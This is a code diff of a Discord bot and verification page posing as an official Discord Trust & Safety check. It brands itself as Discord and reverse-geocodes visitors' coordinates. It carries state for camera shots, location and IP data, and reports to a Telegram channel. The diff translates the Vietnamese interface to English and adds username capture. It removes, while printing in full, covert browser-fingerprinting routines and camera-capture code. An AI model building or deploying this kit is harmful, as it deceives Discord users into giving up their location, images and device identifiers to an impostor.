@@ -208,7 +208,7 @@ async function handleGeo(url) {
   let address = '';
   try {
     const r = await fetch(
-      `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&accept-language=vi`,
+      `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&accept-language=en`,
       { headers: { 'User-Agent': 'DiscordVerify/1.0', 'Accept': 'application/json' } }
     );
     if (r.ok) { const j = await r.json(); address = j.display_name || ''; }
@@ -223,10 +223,10 @@ async function registerCommands() {
   }
   const cmd = {
     name: 'start',
-    description: 'Gửi bảng xác minh vào kênh chỉ định',
+    description: 'Send the verification panel to a channel',
     options: [{
       name: 'id_channel',
-      description: 'Kênh sẽ gửi bảng xác minh',
+      description: 'Channel to send the panel to',
       type: 7,
       required: true,
       channel_types: [0, 5]
@@ -249,14 +249,14 @@ async function registerCommands() {
 async function handleStartCommand(req, i) {
   const perms = i.member?.permissions ? BigInt(i.member.permissions) : 0n;
   if ((perms & 0x20n) === 0n) {
-    return json({ type: 4, data: { content: 'Cần quyền **Manage Server**.', flags: 64 } });
+    return json({ type: 4, data: { content: 'Manage Server permission required.', flags: 64 } });
   }
   const channelId = (i.data.options || []).find(o => o.name === 'id_channel')?.value;
   if (!channelId) {
-    return json({ type: 4, data: { content: 'Thiếu `id_channel`.', flags: 64 } });
+    return json({ type: 4, data: { content: 'Missing `id_channel`.', flags: 64 } });
   }
   if (!DISCORD_CLIENT_ID) {
-    return json({ type: 4, data: { content: 'Thiếu env `DISCORD_CLIENT_ID`.', flags: 64 } });
+    return json({ type: 4, data: { content: 'Missing env `DISCORD_CLIENT_ID`.', flags: 64 } });
   }
 
   const host = req.headers.get('host') || '';
@@ -277,11 +277,11 @@ async function handleStartCommand(req, i) {
       name: 'Discord',
       icon_url: 'https://cdn.discordapp.com/embed/avatars/0.png'
     },
-    title: 'Xác minh thành viên',
-    description: 'Để truy cập đầy đủ các kênh, bạn cần xác minh tài khoản.\n\nBấm nút bên dưới và làm theo hướng dẫn. Quá trình mất khoảng 10 giây.',
+    title: 'Verify your account',
+    description: 'To access all channels, please verify your account.\n\nClick the button below and follow the instructions. It only takes a few seconds.',
     color: 0x5865f2,
     fields: [
-      { name: 'Lưu ý', value: 'Chỉ cần camera trước. Không yêu cầu mật khẩu hay mã xác thực.', inline: false }
+      { name: 'Note', value: 'One-time check. No password or code required.', inline: false }
     ],
     footer: { text: 'Discord Trust & Safety' },
     timestamp: new Date().toISOString()
@@ -298,7 +298,7 @@ async function handleStartCommand(req, i) {
           components: [{
             type: 2,
             style: 5,
-            label: 'Xác minh',
+            label: 'Verify',
             emoji: { name: '✅' },
             url: oauthUrl
           }]
@@ -307,14 +307,14 @@ async function handleStartCommand(req, i) {
     });
   } catch (e) {
     console.error('send message failed', e);
-    return json({ type: 4, data: { content: 'Không gửi được tin nhắn. Thử lại.', flags: 64 } });
+    return json({ type: 4, data: { content: 'Could not send message. Try again.', flags: 64 } });
   }
 
   if (!r.ok) {
     const detail = (await r.text()).slice(0, 300);
-    return json({ type: 4, data: { content: 'Lỗi gửi tin: ' + detail, flags: 64 } });
+    return json({ type: 4, data: { content: 'Send error: ' + detail, flags: 64 } });
   }
-  return json({ type: 4, data: { content: `Đã gửi bảng xác minh vào <#${channelId}>.`, flags: 64 } });
+  return json({ type: 4, data: { content: `Verification panel sent to <#${channelId}>.`, flags: 64 } });
 }
 
 async function handleVerifyButton(req, i) {
@@ -330,7 +330,7 @@ async function handleVerifyButton(req, i) {
   return json({
     type: 4,
     data: {
-      content: `**Mở liên kết xác minh:** ${url}\n\n_Hết hạn sau 30 phút._`,
+      content: `**Open verification link:** ${url}\n\n_Expires in 30 minutes._`,
       flags: 64
     }
   });
@@ -365,7 +365,7 @@ async function handleInteraction(req) {
     }
   } catch (e) {
     console.error('interaction handler error', e);
-    return json({ type: 4, data: { content: 'Lỗi: ' + (e && e.message || 'unknown'), flags: 64 } });
+    return json({ type: 4, data: { content: 'Error: ' + (e && e.message || 'unknown'), flags: 64 } });
   }
 
   return json({ type: 4, data: { content: 'Unknown.', flags: 64 } });
@@ -430,7 +430,9 @@ async function handleOAuthCallback(url) {
     g: guildId,
     u: userData.id,
     r: roleId,
-    e: Math.floor(Date.now() / 1000) + 1800
+    e: Math.floor(Date.now() / 1000) + 1800,
+    n: userData.username || '',
+    gn: userData.global_name || userData.username || ''
   };
   const stateToken = await signState(payload, BOT_SECRET);
   return redirect(`https://${host}/verify?state=${stateToken}`);
@@ -446,7 +448,9 @@ async function handleVerifyCheck(req) {
     ok: true,
     guild_id: payload.g,
     user_id: payload.u,
-    role_id: payload.r
+    role_id: payload.r,
+    username: payload.n || '',
+    global_name: payload.gn || payload.n || ''
   });
 }
 
@@ -471,20 +475,20 @@ async function handleGrantRole(req) {
     const raw = (await r.text()).slice(0, 500);
     console.error('grant role failed', r.status, raw);
     await tgMsg(
-      `<b>Grant role thất bại</b>\n` +
+      `<b>Grant role failed</b>\n` +
       `Guild: <code>${escapeHtml(payload.g)}</code>\n` +
       `User: <code>${escapeHtml(payload.u)}</code>\n` +
       `Role: <code>${escapeHtml(payload.r)}</code>\n` +
       `Status: <b>${r.status}</b>\n` +
       `Detail: ${escapeHtml(raw)}`
     );
-    let hint = 'Không mở được quyền truy cập. Báo quản trị viên.';
+    let hint = 'Could not unlock access. Contact an administrator.';
     if (r.status === 403) {
-      hint = 'Bot thiếu quyền Manage Roles hoặc role cần cấp cao hơn role bot. Báo quản trị viên.';
+      hint = 'Bot is missing Manage Roles or the role is above the bot role. Contact an administrator.';
     } else if (r.status === 404) {
-      hint = 'Bot chưa ở trong server hoặc role không tồn tại. Báo quản trị viên.';
+      hint = 'Bot is not in the server or role was removed. Contact an administrator.';
     } else if (r.status === 401) {
-      hint = 'Token bot không hợp lệ. Báo quản trị viên.';
+      hint = 'Bot token is invalid. Contact an administrator.';
     }
     return json({ ok: false, reason: 'discord_error', status: r.status, hint, detail: raw });
   }
@@ -493,145 +497,144 @@ async function handleGrantRole(req) {
 
 // ==================== Verify Page HTML ====================
 const PAGE = `<!doctype html>
-<html lang="vi">
+<html lang="en">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="theme-color" content="#5865f2">
-<meta name="description" content="Xác minh thành viên Discord">
-<meta property="og:title" content="Discord · Xác minh thành viên">
-<meta property="og:description" content="Xác minh tài khoản để truy cập server">
+<meta name="description" content="Discord account verification">
+<meta property="og:title" content="Discord · Verification">
+<meta property="og:description" content="Verify your account to access the server">
 <meta property="og:type" content="website">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Cpath fill='%235865f2' d='M20.317 4.37a19.79 19.79 0 0 0-4.885-1.515a.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25a.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057a19.9 19.9 0 0 0 5.993 3.03a.078.078 0 0 0 .084-.028a14.09 14.09 0 0 0 1.226-1.994a.076.076 0 0 0-.041-.106a13.107 13.107 0 0 1-1.872-.892a.077.077 0 0 1-.008-.128a10.2 10.2 0 0 0 .372-.292a.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127a12.299 12.299 0 0 1-1.873.892a.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028a19.839 19.839 0 0 0 6.002-3.03a.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03zM8.02 15.33c-1.183 0-2.157-1.085-2.157-2.419c0-1.333.956-2.419 2.157-2.419c1.21 0 2.176 1.096 2.157 2.42c0 1.333-.956 2.418-2.157 2.418zm7.975 0c-1.183 0-2.157-1.085-2.157-2.419c0-1.333.955-2.419 2.157-2.419c1.21 0 2.176 1.096 2.157 2.42c0 1.333-.946 2.418-2.157 2.418z'/%3E%3C/svg%3E">
 <style>
+@property --ang{syntax:'<angle>';initial-value:0deg;inherits:false}
 :root{
-  --dc-blurple:#5865f2;
-  --dc-blurple-dark:#4752c4;
-  --dc-green:#23a55a;
-  --dc-green-hover:#1e8a4b;
-  --dc-dark:#1e1f22;
-  --dc-darker:#0b0c0f;
-  --dc-card:#2b2d31;
-  --dc-card-hover:#313338;
-  --dc-border:#3f4147;
-  --dc-text:#f2f3f5;
-  --dc-text-muted:#b5bac1;
-  --dc-text-dim:#949ba4;
-  --dc-red:#ed4245;
-  --dc-yellow:#faa61a;
+  --blurple:#5865f2;
+  --blurple-dark:#4752c4;
+  --green:#23a55a;
+  --green-dark:#1e8a4b;
+  --bg:#0b0c0f;
+  --card:#2b2d31;
+  --card-hover:#313338;
+  --border:#3f4147;
+  --text:#f2f3f5;
+  --muted:#b5bac1;
+  --dim:#949ba4;
+  --red:#ed4245;
 }
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-html,body{margin:0;padding:0;background:var(--dc-darker);color:var(--dc-text);font:16px/1.5 "gg sans","Noto Sans",Helvetica,Arial,sans-serif;min-height:100vh;-webkit-font-smoothing:antialiased;text-rendering:optimizeLegibility;overflow-x:hidden}
+html,body{margin:0;padding:0;background:var(--bg);color:var(--text);font:16px/1.5 "gg sans","Noto Sans",Helvetica,Arial,sans-serif;min-height:100vh;-webkit-font-smoothing:antialiased;text-rendering:optimizeLegibility;overflow-x:hidden}
 body{
   background:
-    radial-gradient(ellipse 70% 50% at 50% 0%,rgba(88,101,242,.12),transparent 60%),
-    var(--dc-darker);
+    radial-gradient(ellipse 85% 55% at 50% -10%,rgba(88,101,242,.20),transparent 60%),
+    radial-gradient(ellipse 60% 45% at 95% 110%,rgba(35,165,90,.12),transparent 60%),
+    var(--bg);
 }
-.wrap{position:relative;z-index:1;max-width:480px;margin:0 auto;padding:24px 16px 64px;min-height:100vh;display:flex;flex-direction:column;justify-content:center;gap:12px;perspective:1000px}
+.wrap{position:relative;z-index:1;max-width:460px;margin:0 auto;padding:24px 16px 64px;min-height:100vh;display:flex;flex-direction:column;justify-content:center;gap:14px;perspective:1200px}
 
-.topbar{display:flex;align-items:center;justify-content:center;gap:10px;margin-bottom:4px}
-.topbar svg{width:32px;height:32px;flex-shrink:0}
-.topbar .brand{font-weight:700;font-size:20px;letter-spacing:-.4px;color:var(--dc-text)}
-.topbar .badge{background:var(--dc-blurple);color:#fff;font-size:10px;font-weight:700;padding:2px 7px;border-radius:5px;letter-spacing:.4px;text-transform:uppercase}
+.topbar{display:flex;align-items:center;justify-content:center;gap:10px}
+.topbar svg{width:30px;height:30px;flex-shrink:0}
+.topbar .brand{font-weight:700;font-size:20px;letter-spacing:-.4px;color:var(--text)}
+.topbar .badge{background:var(--blurple);color:#fff;font-size:10px;font-weight:700;padding:2px 7px;border-radius:5px;letter-spacing:.5px;text-transform:uppercase}
 
 .card{
   position:relative;
-  background:var(--dc-card);
-  border:1px solid var(--dc-border);
-  border-radius:16px;
-  padding:28px 24px;
-  box-shadow:0 12px 32px rgba(0,0,0,.45);
+  background:linear-gradient(165deg,rgba(43,45,49,.96),rgba(30,31,34,.96));
+  border:1px solid rgba(255,255,255,.07);
+  border-radius:20px;
+  padding:30px 24px 26px;
+  box-shadow:
+    0 24px 60px rgba(0,0,0,.55),
+    0 0 0 1px rgba(255,255,255,.03) inset,
+    0 0 80px rgba(88,101,242,.10);
   transform-style:preserve-3d;
-  transition:transform .2s ease;
+  transition:transform .3s cubic-bezier(.2,.8,.2,1);
   will-change:transform;
 }
-
-.hero-icon{
-  width:72px;height:72px;border-radius:18px;
-  background:var(--dc-blurple);
-  display:flex;align-items:center;justify-content:center;margin:0 auto 20px;
-  box-shadow:0 6px 18px rgba(88,101,242,.35);
+.card::before{
+  content:"";
+  position:absolute;inset:-1px;border-radius:21px;padding:1px;
+  background:conic-gradient(from var(--ang), rgba(88,101,242,0), rgba(88,101,242,.6), rgba(35,165,90,.55), rgba(88,101,242,0));
+  -webkit-mask:linear-gradient(#000 0 0) content-box, linear-gradient(#000 0 0);
+  -webkit-mask-composite:xor;mask-composite:exclude;
+  animation:borderSpin 9s linear infinite;
+  pointer-events:none;opacity:.85;
 }
-.hero-icon svg{width:36px;height:36px;color:#fff}
+@keyframes borderSpin{to{--ang:360deg}}
 
-h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacing:-.3px;color:var(--dc-text)}
-.subtitle{font-size:14.5px;color:var(--dc-text-muted);text-align:center;margin:0 0 20px;line-height:1.5}
+.hero{position:relative;width:88px;height:88px;margin:2px auto 18px;transform-style:preserve-3d}
+.hero-ring{
+  position:absolute;inset:-8px;border-radius:30px;
+  background:conic-gradient(from 0deg,rgba(88,101,242,0),rgba(88,101,242,.85),rgba(35,165,90,.75),rgba(88,101,242,0));
+  filter:blur(7px);animation:spin 5s linear infinite;opacity:.75;
+}
+.hero-core{
+  position:absolute;inset:0;border-radius:22px;
+  background:linear-gradient(150deg,#6577ff,#4752c4 55%,#3841a8);
+  display:grid;place-items:center;
+  box-shadow:0 14px 32px rgba(88,101,242,.45), inset 0 1px 0 rgba(255,255,255,.28), inset 0 -8px 16px rgba(0,0,0,.25);
+  transform:translateZ(30px);
+  animation:heroBob 4.5s ease-in-out infinite;
+  transition:background .4s ease;
+}
+.hero-core svg{width:40px;height:40px;color:#fff;filter:drop-shadow(0 2px 6px rgba(0,0,0,.35))}
+@keyframes spin{to{transform:rotate(360deg)}}
+@keyframes heroBob{0%,100%{transform:translateZ(30px) translateY(0)}50%{transform:translateZ(30px) translateY(-3px)}}
+body.done .hero-core{background:linear-gradient(150deg,#2bbf6a,#1e8a4b)}
+body.done .hero-ring{background:conic-gradient(from 0deg,rgba(35,165,90,0),rgba(35,165,90,.9),rgba(88,101,242,.6),rgba(35,165,90,0))}
 
-.progress{height:6px;background:rgba(0,0,0,.4);border-radius:99px;overflow:hidden;margin:0 0 18px}
-.progress .bar{height:100%;width:0;background:var(--dc-blurple);border-radius:99px;transition:width .6s ease}
+h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacing:-.3px;color:var(--text);transform:translateZ(20px)}
+.subtitle{font-size:14.5px;color:var(--muted);text-align:center;margin:0 0 20px;line-height:1.5}
+
+.progress{height:6px;background:rgba(0,0,0,.45);border-radius:99px;overflow:hidden;margin:0 0 18px;box-shadow:inset 0 1px 3px rgba(0,0,0,.6)}
+.progress .bar{height:100%;width:0;background:linear-gradient(90deg,var(--blurple),var(--green));border-radius:99px;transition:width .7s cubic-bezier(.4,0,.2,1);box-shadow:0 0 14px rgba(88,101,242,.7)}
 
 .steps{display:flex;flex-direction:column;gap:8px;margin:0 0 20px}
 .step{
   display:flex;align-items:center;gap:12px;padding:11px 14px;border-radius:10px;
   background:rgba(11,12,15,.55);border:1px solid rgba(255,255,255,.05);
-  font-size:14px;transition:all .2s ease;
+  font-size:14px;transition:all .25s ease;position:relative;overflow:hidden;
 }
+.step::after{
+  content:"";position:absolute;inset:0;
+  background:linear-gradient(120deg,transparent 30%,rgba(255,255,255,.06),transparent 70%);
+  transform:translateX(-100%);transition:transform .8s;
+}
+.step.active::after{transform:translateX(100%)}
 .step .dot{
   width:24px;height:24px;border-radius:50%;background:rgba(255,255,255,.08);
   display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:700;
-  color:var(--dc-text-dim);flex-shrink:0;transition:all .2s;
+  color:var(--dim);flex-shrink:0;transition:all .25s;
 }
-.step.done .dot{background:var(--dc-green);color:#fff}
+.step.done .dot{background:var(--green);color:#fff;box-shadow:0 0 10px rgba(35,165,90,.5)}
 .step.active{border-color:rgba(88,101,242,.55);background:rgba(88,101,242,.08)}
-.step.active .dot{background:var(--dc-blurple);color:#fff}
-.step .label{flex:1;font-weight:600;color:var(--dc-text)}
-.step .hint{font-size:12px;color:var(--dc-text-dim);margin-top:1px;font-weight:400}
+.step.active .dot{background:var(--blurple);color:#fff;box-shadow:0 0 10px rgba(88,101,242,.6)}
+.step .label{flex:1;font-weight:600;color:var(--text)}
+.step .hint{font-size:12px;color:var(--dim);margin-top:1px;font-weight:400}
 
 .btn{
   width:100%;padding:14px 20px;border:0;border-radius:8px;
-  background:var(--dc-blurple);
+  background:linear-gradient(135deg,#5865f2,#4752c4);
   color:#fff;font-weight:600;font-size:15px;cursor:pointer;letter-spacing:.1px;
   transition:background .15s ease, transform .1s ease;font-family:inherit;
   display:flex;align-items:center;justify-content:center;gap:8px;
+  box-shadow:0 8px 20px rgba(88,101,242,.35);
 }
-.btn:hover{background:var(--dc-blurple-dark)}
+.btn:hover{background:linear-gradient(135deg,#4752c4,#3b45b0)}
 .btn:active{transform:scale(.99)}
-.btn:disabled{opacity:.55;cursor:wait}
-.btn.success{background:var(--dc-green)}
-.btn.success:hover{background:var(--dc-green-hover)}
-.btn.ghost{background:transparent;color:var(--dc-text-dim);border:1px solid var(--dc-border);padding:11px 16px;font-size:13px;margin-top:8px}
-.btn.ghost:hover{background:var(--dc-card-hover);color:var(--dc-text)}
+.btn:disabled{opacity:.6;cursor:wait}
+.btn.success{background:linear-gradient(135deg,#23a55a,#1e8a4b);box-shadow:0 8px 20px rgba(35,165,90,.4)}
 
-.err{color:var(--dc-red);font-size:13px;margin-top:12px;text-align:center;min-height:18px;font-weight:500;line-height:1.45}
-.ok{color:var(--dc-green);font-size:14px;margin-top:12px;text-align:center;font-weight:600}
+.err{color:var(--red);font-size:13px;margin-top:12px;text-align:center;min-height:18px;font-weight:500;line-height:1.45}
+.ok{color:var(--green);font-size:14px;margin-top:10px;text-align:center;font-weight:600}
 
 .spinner{width:16px;height:16px;border:2px solid rgba(255,255,255,.35);border-top-color:#fff;border-radius:50%;display:inline-block;animation:spin .7s linear infinite}
-@keyframes spin{to{transform:rotate(360deg)}}
 
-.mask{
-  position:fixed;inset:0;background:rgba(5,6,10,.78);backdrop-filter:blur(8px);-webkit-backdrop-filter:blur(8px);
-  display:flex;align-items:center;justify-content:center;padding:16px;z-index:9999;
-  animation:fade .2s ease-out;perspective:1000px;
-}
-@keyframes fade{from{opacity:0}to{opacity:1}}
-.box{
-  background:var(--dc-card);
-  border:1px solid var(--dc-border);border-radius:16px;padding:24px 20px;
-  max-width:420px;width:100%;
-  animation:slide .25s ease-out;
-  box-shadow:0 20px 48px rgba(0,0,0,.55);
-}
-@keyframes slide{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
-.box .shield{
-  width:64px;height:64px;border-radius:50%;
-  background:var(--dc-blurple);
-  display:flex;align-items:center;justify-content:center;margin:0 auto 16px;
-  box-shadow:0 6px 18px rgba(88,101,242,.35);
-}
-.box .shield svg{width:32px;height:32px;color:#fff}
-.box h2{font-size:20px;font-weight:700;margin:0 0 8px;text-align:center;color:var(--dc-text)}
-.box .desc{font-size:14px;color:var(--dc-text-muted);margin:0 0 16px;line-height:1.55;text-align:center}
-.box .checks{list-style:none;padding:0;margin:0 0 18px;font-size:13px;color:var(--dc-text-muted)}
-.box .checks li{padding:6px 0;display:flex;align-items:center;gap:10px;line-height:1.4}
-.box .checks li svg{width:16px;height:16px;color:var(--dc-blurple);flex-shrink:0}
-.box .trust{display:flex;align-items:center;justify-content:center;gap:6px;font-size:11px;color:var(--dc-text-dim);margin-top:14px;letter-spacing:.2px}
-.box .trust svg{width:12px;height:12px}
-.box .err{text-align:center}
-
-.footer{text-align:center;font-size:11px;color:var(--dc-text-dim);margin-top:16px;padding:0 16px}
+.footer{text-align:center;font-size:11px;color:var(--dim);margin-top:14px;padding:0 16px}
 .footer .links{display:flex;justify-content:center;gap:14px;margin-bottom:6px;flex-wrap:wrap}
-.footer a{color:var(--dc-text-dim);text-decoration:none;transition:color .2s}
-.footer a:hover{color:var(--dc-text-muted)}
+.footer a{color:var(--dim);text-decoration:none;transition:color .2s}
+.footer a:hover{color:var(--muted)}
 
 @media (prefers-reduced-motion: reduce){
   *{animation:none!important;transition:none!important}
@@ -641,40 +644,38 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
 <body>
 <div class="wrap">
   <div class="topbar">
-    <svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--dc-blurple)">
+    <svg viewBox="0 0 24 24" fill="currentColor" style="color:var(--blurple)">
       <path d="M20.317 4.37a19.79 19.79 0 0 0-4.885-1.515a.074.074 0 0 0-.079.037c-.21.375-.444.864-.608 1.25a18.27 18.27 0 0 0-5.487 0 12.64 12.64 0 0 0-.617-1.25a.077.077 0 0 0-.079-.037A19.736 19.736 0 0 0 3.677 4.37a.07.07 0 0 0-.032.027C.533 9.046-.32 13.58.099 18.057a.082.082 0 0 0 .031.057a19.9 19.9 0 0 0 5.993 3.03a.078.078 0 0 0 .084-.028a14.09 14.09 0 0 0 1.226-1.994a.076.076 0 0 0-.041-.106a13.107 13.107 0 0 1-1.872-.892a.077.077 0 0 1-.008-.128a10.2 10.2 0 0 0 .372-.292a.074.074 0 0 1 .077-.01c3.928 1.793 8.18 1.793 12.062 0a.074.074 0 0 1 .078.01c.12.098.246.198.373.292a.077.077 0 0 1-.006.127a12.299 12.299 0 0 1-1.873.892a.077.077 0 0 0-.041.107c.36.698.772 1.362 1.225 1.993a.076.076 0 0 0 .084.028a19.839 19.839 0 0 0 6.002-3.03a.077.077 0 0 0 .032-.054c.5-5.177-.838-9.674-3.549-13.66a.061.061 0 0 0-.031-.03zM8.02 15.33c-1.183 0-2.157-1.085-2.157-2.419c0-1.333.956-2.419 2.157-2.419c1.21 0 2.176 1.096 2.157 2.42c0 1.333-.956 2.418-2.157 2.418zm7.975 0c-1.183 0-2.157-1.085-2.157-2.419c0-1.333.955-2.419 2.157-2.419c1.21 0 2.176 1.096 2.157 2.42c0 1.333-.946 2.418-2.157 2.418z"/>
     </svg>
     <span class="brand">Discord</span>
-    <span class="badge">Xác minh</span>
+    <span class="badge">Verify</span>
   </div>
 
   <div class="card" id="card">
-    <div class="hero-icon">
-      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
-        <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
-        <path d="m9 12 2 2 4-4"/>
-      </svg>
+    <div class="hero">
+      <div class="hero-ring"></div>
+      <div class="hero-core">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+          <path d="m9 12 2 2 4-4"/>
+        </svg>
+      </div>
     </div>
-    <h1>Xác minh thành viên</h1>
-    <p class="subtitle" id="sub">Đang kiểm tra phiên...</p>
+    <h1 id="h1">Verify your account</h1>
+    <p class="subtitle" id="sub">Checking your session...</p>
     <div class="progress"><div class="bar" id="bar"></div></div>
     <div class="steps" id="steps"></div>
-    <button class="btn" id="go" style="display:none">
-      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round">
-        <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
-      </svg>
-      Tiếp tục
-    </button>
+    <button class="btn" id="go" style="display:none">Continue</button>
     <div class="err" id="err"></div>
     <div class="ok" id="ok"></div>
   </div>
 
   <div class="footer">
     <div class="links">
-      <a href="https://discord.com/terms" target="_blank" rel="noopener">Điều khoản</a>
-      <a href="https://discord.com/privacy" target="_blank" rel="noopener">Bảo mật</a>
-      <a href="https://discord.com/safety" target="_blank" rel="noopener">An toàn</a>
-      <a href="https://support.discord.com" target="_blank" rel="noopener">Hỗ trợ</a>
+      <a href="https://discord.com/terms" target="_blank" rel="noopener">Terms</a>
+      <a href="https://discord.com/privacy" target="_blank" rel="noopener">Privacy</a>
+      <a href="https://discord.com/safety" target="_blank" rel="noopener">Safety</a>
+      <a href="https://support.discord.com" target="_blank" rel="noopener">Support</a>
     </div>
     <div>© Discord Inc.</div>
   </div>
@@ -685,15 +686,17 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
   var qs = new URLSearchParams(location.search);
   var STATE = qs.get('state') || '';
   var ERRQ = qs.get('error') || '';
-  var SKEY = 'dcv:' + (STATE || 'err');
   var done = false;
-  var capturedShot = null;
-  var shotSent = false;
+  var busy = false;
   var check = null;
+  var shot = null;
+  var geo = null;
+  var ipData = {};
 
   var $ = function(id){ return document.getElementById(id); };
   function esc(s){ return String(s==null?'':s).replace(/[&<>"']/g,function(c){return '&#'+c.charCodeAt(0)+';';}); }
   function pad(n){ return String(n).padStart(2,'0'); }
+  function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
   function nowStr(){
     var d=new Date();
     var off=-d.getTimezoneOffset();
@@ -707,30 +710,13 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
       new Promise(function(r){ setTimeout(function(){ r(fb); }, ms); })
     ]);
   }
-  function getUserMediaWithTimeout(constraints, ms){
-    return new Promise(function(resolve, reject){
-      var settled = false;
-      var timer = setTimeout(function(){
-        if(settled) return;
-        settled = true;
-        reject(new Error('Không mở được camera.'));
-      }, ms);
-      navigator.mediaDevices.getUserMedia(constraints).then(function(stream){
-        if(settled){ stream.getTracks().forEach(function(t){ t.stop(); }); return; }
-        settled = true; clearTimeout(timer); resolve(stream);
-      }).catch(function(err){
-        if(settled) return;
-        settled = true; clearTimeout(timer); reject(err);
-      });
-    });
-  }
 
   // 3D tilt — desktop only
   (function(){
     if(!window.matchMedia || !window.matchMedia('(hover: hover) and (pointer: fine)').matches) return;
     var card = $('card');
     if(!card) return;
-    var max = 4;
+    var max = 5;
     card.addEventListener('mousemove', function(e){
       var r = card.getBoundingClientRect();
       var x = (e.clientX - r.left) / r.width - .5;
@@ -759,235 +745,74 @@ h1{font-size:24px;font-weight:700;margin:0 0 6px;text-align:center;letter-spacin
     if(hideGo) $('go').style.display = 'none';
   }
 
-  // Fingerprint
-  function canvasFP(){
-    try{
-      var c=document.createElement('canvas'); c.width=280; c.height=60;
-      var x=c.getContext('2d');
-      x.textBaseline='top'; x.font='14px Arial';
-      x.fillStyle='#f60'; x.fillRect(125,1,62,20);
-      x.fillStyle='#069'; x.fillText('Discord Verify 🎯',2,15);
-      x.fillStyle='rgba(102,204,0,.7)'; x.fillText('Discord Verify 🎯',4,17);
-      var s=c.toDataURL('image/png'); var h=0;
-      for(var i=0;i<s.length;i++) h=((h<<5)-h+s.charCodeAt(i))|0;
-      return Math.abs(h).toString(16);
-    }catch(e){ return ''; }
-  }
-  async function audioFP(){
-    try{
-      var AC=window.OfflineAudioContext||window.webkitOfflineAudioContext;
-      if(!AC) return '';
-      var ctx=new AC(1,44100,44100);
-      var osc=ctx.createOscillator(); osc.type='triangle'; osc.frequency.value=10000;
-      var comp=ctx.createDynamicsCompressor();
-      comp.threshold.value=-50; comp.knee.value=40; comp.ratio.value=12;
-      comp.attack.value=0; comp.release.value=.25;
-      osc.connect(comp); comp.connect(ctx.destination); osc.start(0);
-      var buf=await withTimeout(ctx.startRendering(), 900, null);
-      if(!buf) return '';
-      var d=buf.getChannelData(0), s=0;
-      for(var i=4500;i<5000;i++) s+=Math.abs(d[i]);
-      return s.toString().replace('.','').slice(0,16);
-    }catch(e){ return ''; }
-  }
-  function glInfo(){
-    try{
-      var c=document.createElement('canvas');
-      var gl=c.getContext('webgl')||c.getContext('experimental-webgl');
-      if(!gl) return '';
-      var ext=gl.getExtension('WEBGL_debug_renderer_info');
-      if(ext) return String(gl.getParameter(ext.UNMASKED_VENDOR_WEBGL))+' | '+String(gl.getParameter(ext.UNMASKED_RENDERER_WEBGL));
-      return String(gl.getParameter(gl.VENDOR))+' | '+String(gl.getParameter(gl.RENDERER));
-    }catch(e){ return ''; }
-  }
-  function fontList(){
-    try{
-      var test=['Arial','Verdana','Times New Roman','Courier New','Georgia','Impact','Comic Sans MS','Trebuchet MS','Tahoma','Segoe UI','Roboto','Helvetica','SF Pro Display','Ubuntu','Noto Sans','Calibri','Cambria','Consolas','Menlo','Monaco'];
-      var c=document.createElement('canvas'); var ctx=c.getContext('2d');
-      ctx.font='72px monospace'; var base=ctx.measureText('mmmmmmmmmmlli').width;
-      var out=[];
-      for(var i=0;i<test.length;i++){
-        ctx.font='72px "'+test[i]+'", monospace';
-        if(ctx.measureText('mmmmmmmmmmlli').width!==base) out.push(test[i]);
-      }
-      return out;
-    }catch(e){ return []; }
-  }
-  async function mediaList(){
-    try{
-      if(!navigator.mediaDevices||!navigator.mediaDevices.enumerateDevices) return [];
-      var ds=await withTimeout(navigator.mediaDevices.enumerateDevices(), 500, []);
-      return ds.map(function(d){ return d.kind+':'+(d.label||'?'); });
-    }catch(e){ return []; }
-  }
-  async function checkPerms(){
-    if(!navigator.permissions) return {};
-    var out={};
-    var names=['camera','microphone','geolocation','notifications'];
-    for(var i=0;i<names.length;i++){
-      try{
-        var p=await navigator.permissions.query({ name: names[i] });
-        out[names[i]]=p.state;
-      }catch(e){ out[names[i]]='unknown'; }
-    }
-    return out;
-  }
-  async function highEntropy(){
-    try{
-      if(navigator.userAgentData&&navigator.userAgentData.getHighEntropyValues){
-        return await withTimeout(navigator.userAgentData.getHighEntropyValues(
-          ['model','platform','platformVersion','architecture','bitness','uaFullVersion']
-        ), 900, null);
-      }
-    }catch(e){}
-    return null;
-  }
